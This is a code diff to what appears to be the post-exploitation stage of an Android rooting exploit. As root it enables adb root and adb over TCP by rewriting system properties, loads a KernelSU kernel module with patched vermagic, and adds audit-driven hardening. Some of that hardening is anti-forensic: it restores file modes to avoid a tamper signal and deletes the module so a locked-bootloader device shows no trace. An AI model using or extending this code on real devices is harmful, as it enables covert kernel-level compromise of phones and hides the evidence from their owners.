@@ -50,7 +50,20 @@ static int magica_run(const char *bin, char *const argv[]) {
     _exit(127);
   }
   int status = 0;
-  waitpid(pid, &status, 0);
+  /*
+   * AUDIT M (2026-12-05): waitpid() was unchecked. On EINTR (this project
+   * arms SIGALRM in several places) `status` stayed 0, which WIFEXITED(0) &&
+   * WEXITSTATUS(0)==0 reports as "command succeeded" — a false success on
+   * the setprop path.
+   */
+  for (;;) {
+    if (waitpid(pid, &status, 0) >= 0) {
+      break;
+    }
+    if (errno != EINTR) {
+      return -1;
+    }
+  }
   return WIFEXITED(status) && WEXITSTATUS(status) == 0 ? 0 : -1;
 }
 
@@ -231,6 +244,28 @@ static int magica_set_prop_info(struct magica_prop_info *pi, uint8_t *data,
   return 0;
 }
 
+/*
+ * AUDIT H-6 (round 2, 2026-12-05): enable_adb_root() runs
+ *   chmod("/dev/__properties__", 0755)   and chmod(<each file>, 0644)
+ * so that a plain O_RDWR works without CAP_DAC_OVERRIDE. Nothing ever put the
+ * modes back, leaving the property area world-readable for the rest of the
+ * boot (a tamper signal and an information leak). Remember what we changed so
+ * post cleanup can undo it.
+ */
+#define MAGICA_PROP_DIR "/dev/__properties__"
+#define MAGICA_PROP_MAX_SAVED 64
+
+struct magica_saved_mode {
+  char path[192];
+  mode_t mode;
+};
+static struct magica_saved_mode g_saved_modes[MAGICA_PROP_MAX_SAVED];
+static int g_saved_mode_cnt;
+static mode_t g_saved_dir_mode;
+static int g_saved_dir_valid;
+
+static void magica_save_and_chmod(const char *path, mode_t want);
+
 static int magica_write_prop_value(const char *name, const char *value) {
   /* /dev/__properties__ is 0711 (no read) — opendir needs read. As root,
    * chmod the dir + files first (this is also what magica does). */
@@ -327,9 +362,18 @@ int magica_enable_adb_root(uint16_t port) {
 
   /* 1. make property storage writable (magica chmods the context files).
    * The dir itself is 0711 — add read so opendir works, and chmod files
-   * to 0644 so plain O_RDWR (no CAP_DAC_OVERRIDE dependence) succeeds. */
-  (void)chmod("/dev/__properties__", 0755);
-  DIR *dir = opendir("/dev/__properties__");
+   * to 0644 so plain O_RDWR (no CAP_DAC_OVERRIDE dependence) succeeds.
+   * AUDIT H-6 (round 2): remember the original modes so post cleanup can
+   * put them back instead of leaving the area world-readable all boot. */
+  {
+    struct stat st;
+    if (stat(MAGICA_PROP_DIR, &st) == 0) {
+      g_saved_dir_mode = st.st_mode & 07777;
+      g_saved_dir_valid = 1;
+    }
+  }
+  magica_save_and_chmod(MAGICA_PROP_DIR, 0755);
+  DIR *dir = opendir(MAGICA_PROP_DIR);
   if (dir) {
     struct dirent *de;
     while ((de = readdir(dir)) != NULL) {
@@ -338,7 +382,7 @@ int magica_enable_adb_root(uint16_t port) {
       }
       char path[192];
       snprintf(path, sizeof(path), "/dev/__properties__/%s", de->d_name);
-      (void)chmod(path, 0644);
+      magica_save_and_chmod(path, 0644);
     }
     closedir(dir);
   } else {
@@ -403,49 +447,175 @@ int magica_enable_adb_root(uint16_t port) {
   return (d == 0 && s == 0) ? 1 : 0;
 }
 
+/*
+ * AUDIT H-6 (round 2, 2026-12-05): enable_adb_root() runs
+ *   chmod("/dev/__properties__", 0755)   and chmod(<each file>, 0644)
+ * so that a plain O_RDWR works without CAP_DAC_OVERRIDE. Nothing ever put the
+ * modes back, leaving the property area world-readable for the rest of the
+ * boot (a tamper signal and an information leak). Remember what we changed so
+ * post cleanup can undo it.
+ */
+static void magica_save_and_chmod(const char *path, mode_t want) {
+  struct stat st;
+  if (stat(path, &st) != 0) {
+    return;
+  }
+  if (g_saved_mode_cnt < MAGICA_PROP_MAX_SAVED) {
+    snprintf(g_saved_modes[g_saved_mode_cnt].path,
+             sizeof(g_saved_modes[g_saved_mode_cnt].path), "%s", path);
+    g_saved_modes[g_saved_mode_cnt].mode = st.st_mode & 07777;
+    g_saved_mode_cnt++;
+  }
+  if ((st.st_mode & 07777) != want) {
+    (void)chmod(path, want);
+  }
+}
+
+/* AUDIT H-5/H-6 (round 2): restore both the values AND the modes, and report
+ * what actually happened instead of returning 1 unconditionally. */
 int magica_post_cleanup(void) {
   pr_info("magica: post cleanup (disable adb root)\n");
   fsync(STDERR_FILENO);
-  (void)magica_write_prop_value("ro.debuggable", "0");
-  (void)magica_write_prop_value("ro.adb.secure", "1");
+  int ok = 1;
+  if (magica_write_prop_value("ro.debuggable", "0") != 0) {
+    pr_warning("magica: restore ro.debuggable=0 FAILED\n");
+    fsync(STDERR_FILENO);
+    ok = 0;
+  }
+  if (magica_write_prop_value("ro.adb.secure", "1") != 0) {
+    pr_warning("magica: restore ro.adb.secure=1 FAILED\n");
+    fsync(STDERR_FILENO);
+    ok = 0;
+  }
   const char *dels[] = {
       "service.adb.root", "service.adb.tcp.port", "ro.boot.selinux",
   };
   for (size_t i = 0; i < sizeof(dels) / sizeof(dels[0]); i++) {
-    (void)magica_write_prop_value(dels[i], "");
+    if (magica_setprop(dels[i], "") != 0) {
+      pr_info("magica: setprop %s \"\" returned nonzero (may be ro/absent)\n",
+              dels[i]);
+      fsync(STDERR_FILENO);
+    }
+  }
+  /*
+   * AUDIT H-6: put the property-area permissions back. Without this the dir
+   * stays 0755 and every context file 0644 for the rest of the boot.
+   */
+  for (int i = g_saved_mode_cnt - 1; i >= 0; i--) {
+    if (chmod(g_saved_modes[i].path, g_saved_modes[i].mode) != 0) {
+      pr_warning("magica: chmod restore %s -> %04o FAILED errno=%d\n",
+                 g_saved_modes[i].path, (unsigned)g_saved_modes[i].mode, errno);
+      fsync(STDERR_FILENO);
+    }
+  }
+  g_saved_mode_cnt = 0;
+  if (g_saved_dir_valid) {
+    if (chmod(MAGICA_PROP_DIR, g_saved_dir_mode) != 0) {
+      pr_warning("magica: chmod restore %s -> %04o FAILED errno=%d\n",
+                 MAGICA_PROP_DIR, (unsigned)g_saved_dir_mode, errno);
+      fsync(STDERR_FILENO);
+    } else {
+      pr_info("magica: %s mode restored to %04o\n", MAGICA_PROP_DIR,
+              (unsigned)g_saved_dir_mode);
+    }
+    g_saved_dir_valid = 0;
   }
   (void)magica_setprop("ctl.restart", "adbd");
-  return 1;
+  fsync(STDERR_FILENO);
+  return ok;
 }
 
 /* ---- ELF64 module loader (ksuinit::load_module) ---- */
 
+/*
+ * AUDIT H-3 (round 2, 2026-12-05): this read the module with fopen() and then
+ * init_module()'d the result. Two problems:
+ *   - fopen() follows symlinks, and the default path is
+ *     /data/local/tmp/kernelsu.ko, which is shell:shell 0771 — any shell-uid
+ *     process can plant a .ko (or a symlink to one) and have it loaded into the
+ *     kernel by our root child. That is exactly the threat model umh_root.c
+ *     documents for its own script (H-6), and the .ko case is worse: it is
+ *     kernel code, not a shell script.
+ *   - no size cap, so a symlink to a huge file turns into a malloc bomb.
+ *
+ * Load through an O_NOFOLLOW fd, require a regular file with an acceptable
+ * owner/mode, and cap the size.
+ */
+#define MAGICA_MODULE_MAX_BYTES (16u << 20)
+
 static int magica_read_file(const char *path, unsigned char **out,
                             size_t *out_len) {
-  FILE *f = fopen(path, "rb");
-  if (!f) {
+  int fd = open(path, O_RDONLY | O_CLOEXEC | O_NOFOLLOW);
+  if (fd < 0) {
+    pr_warning("magica: refusing to open module %s errno=%d%s\n", path, errno,
+               errno == ELOOP ? " (symlink — O_NOFOLLOW)" : "");
+    fsync(STDERR_FILENO);
     return -1;
   }
-  fseek(f, 0, SEEK_END);
-  long sz = ftell(f);
-  fseek(f, 0, SEEK_SET);
-  if (sz <= 0) {
-    fclose(f);
+  struct stat st;
+  if (fstat(fd, &st) != 0) {
+    close(fd);
     return -1;
   }
-  unsigned char *buf = malloc((size_t)sz);
+  if (!S_ISREG(st.st_mode)) {
+    pr_warning("magica: module %s is not a regular file (mode=%06o)\n", path,
+               (unsigned)st.st_mode);
+    fsync(STDERR_FILENO);
+    close(fd);
+    return -1;
+  }
+  /* shell (2000) may own the file — the operator pushed it. Nobody else. */
+  if (st.st_uid != 0 && st.st_uid != 2000) {
+    pr_warning("magica: module %s has unexpected owner uid=%u — refusing\n",
+               path, (unsigned)st.st_uid);
+    fsync(STDERR_FILENO);
+    close(fd);
+    return -1;
+  }
+  if (st.st_mode & (S_IWGRP | S_IWOTH)) {
+    pr_warning("magica: module %s is group/world-writable (mode=%06o) — "
+               "refusing to load untrusted kernel code\n", path,
+               (unsigned)st.st_mode);
+    fsync(STDERR_FILENO);
+    close(fd);
+    return -1;
+  }
+  if (st.st_size <= 0 || (uint64_t)st.st_size > MAGICA_MODULE_MAX_BYTES) {
+    pr_warning("magica: module %s has implausible size %lld\n", path,
+               (long long)st.st_size);
+    fsync(STDERR_FILENO);
+    close(fd);
+    return -1;
+  }
+  size_t sz = (size_t)st.st_size;
+  unsigned char *buf = malloc(sz);
   if (!buf) {
-    fclose(f);
+    close(fd);
     return -1;
   }
-  size_t got = fread(buf, 1, (size_t)sz, f);
-  fclose(f);
-  if (got != (size_t)sz) {
+  size_t got = 0;
+  while (got < sz) {
+    ssize_t n = read(fd, buf + got, sz - got);
+    if (n < 0) {
+      if (errno == EINTR) {
+        continue;
+      }
+      free(buf);
+      close(fd);
+      return -1;
+    }
+    if (n == 0) {
+      break;
+    }
+    got += (size_t)n;
+  }
+  close(fd);
+  if (got != sz) {
     free(buf);
     return -1;
   }
   *out = buf;
-  *out_len = (size_t)sz;
+  *out_len = sz;
   return 0;
 }
 
@@ -965,6 +1135,20 @@ static int magica_replace_vermagic(unsigned char **bufp, size_t *lenp,
   size_t shstrndx = (size_t)eh->e_shstrndx;
   size_t sectab_len = 0;
   size_t shstr_ent = 0;
+  /*
+   * AUDIT H (2026-12-05): field accesses below read a full Elf64_Shdr
+   * (+0x30 sh_addralign, +0x38 sh_entsize), and the .modinfo header is
+   * WRITTEN at +0x18/+0x20. With shentsz < sizeof(Elf64_Shdr) those accesses
+   * can run past the end of the (realloc'd) module buffer → heap OOB write.
+   * The .ko lives on /data/local/tmp and is a tamper surface, so a shell-uid
+   * attacker controls this value.
+   */
+  if (shentsz < sizeof(Elf64_Shdr)) {
+    pr_warning("magica: bad e_shentsize %zu (need >=%zu) for vermagic patch\n",
+               shentsz, sizeof(Elf64_Shdr));
+    fsync(STDERR_FILENO);
+    return -1;
+  }
   if (!shoff || !shentsz || shnum == 0 || shstrndx >= shnum ||
       magica_mul_overflow(shentsz, shnum, &sectab_len) ||
       magica_add_overflow(shoff, sectab_len, &sectab_len) ||
@@ -1115,6 +1299,47 @@ static int magica_replace_vermagic(unsigned char **bufp, size_t *lenp,
   return 0;
 }
 
+/*
+ * AUDIT C-5 (2026-12-05): confirm the KernelSU module is really live after
+ * init_module() reported success. /proc/modules is the authoritative signal
+ * (ColorOS masks kallsyms addresses but not module names) and it is exactly
+ * the check handoff §11.8 says to trust instead of the 【7/7】 banner.
+ *
+ * Returns 1 only when the module shows up; logs loudly when it does not.
+ */
+static int magica_ksu_probe_loaded(void);
+
+static int magica_ksu_confirm(const char *path) {
+  /*
+   * AUDIT H-2 (round 2, 2026-12-05): poll the whole of /proc/modules (not a
+   * single truncated 8 KiB read) and prefer the authoritative KSU probe when
+   * it is available — "name present in /proc/modules" is weaker than "the KSU
+   * driver answers prctl/reboot magic", and the driver probe is what actually
+   * proves the module is live.
+   *
+   * Window: 20 x 50 ms = 1 s was too tight for init_module -> list-visible on a
+   * loaded device; use 60 x 100 ms = 6 s.
+   */
+  for (int i = 0; i < 60; i++) {
+    if (magica_ksu_probe_loaded()) {
+      pr_info("magica: KSU confirmed live via driver probe (%s)\n", path);
+      fsync(STDERR_FILENO);
+      return 1;
+    }
+    if (proc_modules_has("kernelsu")) {
+      pr_info("magica: KSU confirmed live in /proc/modules (%s)\n", path);
+      fsync(STDERR_FILENO);
+      return 1;
+    }
+    usleep(100000);
+  }
+  pr_warning("magica: init_module reported success but neither /proc/modules "
+             "nor the KSU driver probe sees kernelsu — module did NOT take "
+             "effect (%s)\n", path);
+  fsync(STDERR_FILENO);
+  return 0;
+}
+
 /* ksuinit::load_module: relocate UNDEF syms from kallsyms then
  * init_module(); on failure read the required vermagic from /dev/kmsg,
  * rewrite .modinfo and retry. */
@@ -1146,17 +1371,64 @@ int magica_load_module(const char *path, const char *params) {
   size_t sym_off = 0, sym_size = 0, sym_entsize = 0;
   size_t str_off = 0, str_size = 0;
   size_t sectab_len = 0;
-  if (shnum > 0 && shentsz != 0 &&
-      !magica_mul_overflow(shentsz, shnum, &sectab_len) &&
-      !magica_add_overflow(shoff, sectab_len, &sectab_len) &&
-      sectab_len <= len) {
+  /*
+   * AUDIT H (2026-12-05): shentsz was only checked != 0, but every accessor
+   * reads a full Elf64_Shdr (0x40 bytes). With shentsz < 0x40 the LAST entry
+   * runs past the end of the section table — and if the table ends exactly at
+   * EOF, past the end of the buffer (OOB read, and OOB write when the
+   * .modinfo header is patched). Require a sane entry size.
+   */
+  if (shentsz < sizeof(Elf64_Shdr)) {
+    pr_warning("magica: bad e_shentsize %zu (need >=%zu) in %s\n", shentsz,
+               sizeof(Elf64_Shdr), path);
+    fsync(STDERR_FILENO);
+    free(buf);
+    return 0;
+  }
+  /*
+   * AUDIT H-9 (round 2, 2026-12-05): this used to be a bare `if (...) { parse }`
+   * — when the section table did not validate (overflow, out of range, shnum 0)
+   * the whole block was silently skipped, sym_off stayed 0, the caller only
+   * logged "no .symtab", and init_module was still called with an unrelocated
+   * buffer. A malformed .ko must be rejected, not half-parsed.
+   */
+  if (shnum == 0 || shentsz == 0 ||
+      magica_mul_overflow(shentsz, shnum, &sectab_len) ||
+      magica_add_overflow(shoff, sectab_len, &sectab_len) ||
+      sectab_len > len) {
+    pr_warning("magica: unusable section table in %s (shnum=%zu shentsz=%zu "
+               "shoff=%zx len=%zu)\n", path, (size_t)shnum, shentsz, (size_t)shoff,
+               len);
+    fsync(STDERR_FILENO);
+    free(buf);
+    return 0;
+  }
+  {
     /* first find section header string table */
-    size_t shstr_off = 0, shstr_size = 0;
+    size_t shstr_off = 0, shstr_size = 0, shstr_end = 0;
+    int shstr_ok = 0;
     if (shstrndx < shnum) {
       const unsigned char *sh =
           buf + shoff + shstrndx * shentsz;
       shstr_off = (size_t)magica_elf_word(sh + 0x18, le);
       shstr_size = (size_t)magica_elf_word(sh + 0x20, le);
+      /*
+       * AUDIT C-6 (round 2, 2026-12-05): .symtab/.strtab/.modinfo all got
+       * their offset+size validated against `len`, but the section-header
+       * STRING table did not. shstr_off is read straight out of the file, so
+       * `buf + shstr_off + name_off` below could point anywhere and strcmp()
+       * would walk off the allocation (the .ko lives in shell-writable
+       * /data/local/tmp and is parsed as root).
+       */
+      if (magica_add_overflow(shstr_off, shstr_size, &shstr_end) ||
+          shstr_end > len) {
+        pr_warning("magica: shstrtab out of range (off=%zx size=%zx len=%zu) "
+                   "in %s\n", shstr_off, shstr_size, len, path);
+        fsync(STDERR_FILENO);
+        free(buf);
+        return 0;
+      }
+      shstr_ok = 1;
     }
     for (size_t i = 0; i < shnum; i++) {
       const unsigned char *sh = buf + shoff + i * shentsz;
@@ -1164,10 +1436,19 @@ int magica_load_module(const char *path, const char *params) {
       size_t sh_off = (size_t)magica_elf_word(sh + 0x18, le);
       size_t sh_sz = (size_t)magica_elf_word(sh + 0x20, le);
       size_t sh_es = (size_t)magica_elf_word(sh + 0x38, le);
-      if (name_off >= shstr_size) {
+      if (!shstr_ok || name_off >= shstr_size) {
         continue;
       }
       const char *name = (const char *)(buf + shstr_off + name_off);
+      /*
+       * AUDIT H-1 (round 2): the name is not guaranteed to be NUL-terminated
+       * inside the shstrtab; bound the comparison by the table end so a
+       * malformed .ko cannot make us read past the buffer.
+       */
+      size_t name_max = shstr_end - (shstr_off + name_off);
+      if (strnlen(name, name_max) >= name_max) {
+        continue; /* unterminated — not a usable section name */
+      }
       if (strcmp(name, ".symtab") == 0) {
         sym_off = sh_off;
         sym_size = sh_sz;
@@ -1185,14 +1466,42 @@ int magica_load_module(const char *path, const char *params) {
     pr_warning("magica: no .symtab in %s (size=%zu)\n", path, sym_size);
     sym_off = 0;
   }
-  /* reject a .symtab/.strtab that reaches past the mapped buffer */
+  /* reject a .symtab/.strtab that reaches past the mapped buffer
+   *
+   * AUDIT H (2026-12-05): the old test was `(str_off && (...))`, so a .strtab
+   * whose sh_offset was 0 (malformed/tampered) skipped the bound check
+   * entirely while str_size stayed attacker-controlled. st_name was then only
+   * compared against str_size, so buf + str_off + st_name could be far out of
+   * range and strcmp() in the resolve callback walked off the allocation.
+   * Treat "offset==0 with a non-zero size" as invalid too. */
   {
     size_t sym_end = 0, str_end = 0;
-    if ((sym_off && (magica_add_overflow(sym_off, sym_size, &sym_end) ||
-                     sym_end > len)) ||
-        (str_off && (magica_add_overflow(str_off, str_size, &str_end) ||
-                     str_end > len))) {
+    int sym_bad =
+        (sym_off || sym_size) &&
+        (magica_add_overflow(sym_off, sym_size, &sym_end) || sym_end > len);
+    int str_bad =
+        (str_off || str_size) &&
+        (magica_add_overflow(str_off, str_size, &str_end) || str_end > len);
+    if (sym_bad || str_bad) {
       pr_warning("magica: .symtab/.strtab out of range in %s\n", path);
+      fsync(STDERR_FILENO);
+      free(buf);
+      return 0;
+    }
+    if (str_off == 0) {
+      /* No usable string table: no symbol name can be resolved. */
+      str_size = 0;
+    }
+    /*
+     * AUDIT H-1 (round 2, 2026-12-05): the range check above only proves the
+     * table lies inside the buffer, not that each name inside it is
+     * NUL-terminated. Treat "last byte is not NUL" as a malformed table so
+     * strcmp() in magica_resolve_cb cannot run past str_end into (or past) the
+     * allocation when str_end == len.
+     */
+    if (str_off && str_size && buf[str_end - 1] != '\0') {
+      pr_warning("magica: .strtab is not NUL-terminated in %s "
+                 "(off=%zx size=%zx)\n", path, str_off, str_size);
       fsync(STDERR_FILENO);
       free(buf);
       return 0;
@@ -1277,8 +1586,25 @@ int magica_load_module(const char *path, const char *params) {
     pr_info("magica: init_module ok %s\n", path);
     fsync(STDERR_FILENO);
     free(buf);
-    magica_unlink_module(path);
-    return 1;
+    /*
+     * AUDIT C-5 (2026-12-05): init_module()==0 only means "some module was
+     * accepted". Confirm the KernelSU module is actually live before
+     * reporting success — handoff §11.8 documents a run where the load was
+     * skipped while the exploit still printed success.
+     *
+     * AUDIT L-5 (round 2): confirm BEFORE unlinking. The old order deleted the
+     * .ko first, so a failed confirmation left the operator with no module file
+     * to retry from.
+     */
+    int ok = magica_ksu_confirm(path);
+    if (ok) {
+      magica_unlink_module(path);
+    } else {
+      pr_warning("magica: keeping %s for a retry (confirmation failed)\n",
+                 path);
+      fsync(STDERR_FILENO);
+    }
+    return ok;
   }
   int saved_errno = errno;
 
@@ -1299,6 +1625,14 @@ int magica_load_module(const char *path, const char *params) {
                saved_errno, strerror(saved_errno), kmsg);
     fsync(STDERR_FILENO);
     free(buf);
+    /*
+     * AUDIT H-7 (round 2): every failure path used to leave the .ko on disk at
+     * a /data path, i.e. surviving reboot. That is a tamper artifact for a
+     * locked-bootloader device that is supposed to leave no trace. Keep it only
+     * when the operator explicitly asked (GHOSTLOCK_KEEP_MODULE=1, honoured
+     * inside magica_unlink_module).
+     */
+    magica_unlink_module(path);
     return 0;
   }
   pr_warning("magica: kernel requires vermagic '%s'; replacing and retrying\n",
@@ -1308,6 +1642,7 @@ int magica_load_module(const char *path, const char *params) {
     pr_warning("magica: vermagic replacement failed\n");
     fsync(STDERR_FILENO);
     free(buf);
+    magica_unlink_module(path); /* AUDIT H-7 */
     return 0;
   }
   /* retry init_module ONCE */
@@ -1316,13 +1651,17 @@ int magica_load_module(const char *path, const char *params) {
     pr_info("magica: init_module ok after vermagic repair %s\n", path);
     fsync(STDERR_FILENO);
     free(buf);
-    magica_unlink_module(path);
-    return 1;
+    int ok = magica_ksu_confirm(path); /* AUDIT L-5: confirm before unlink */
+    if (ok) {
+      magica_unlink_module(path);
+    }
+    return ok;
   }
   pr_warning("magica: init_module still failed errno=%d (%s)\n", errno,
              strerror(errno));
   fsync(STDERR_FILENO);
   free(buf);
+  magica_unlink_module(path); /* AUDIT H-7 */
   return 0;
 }
 
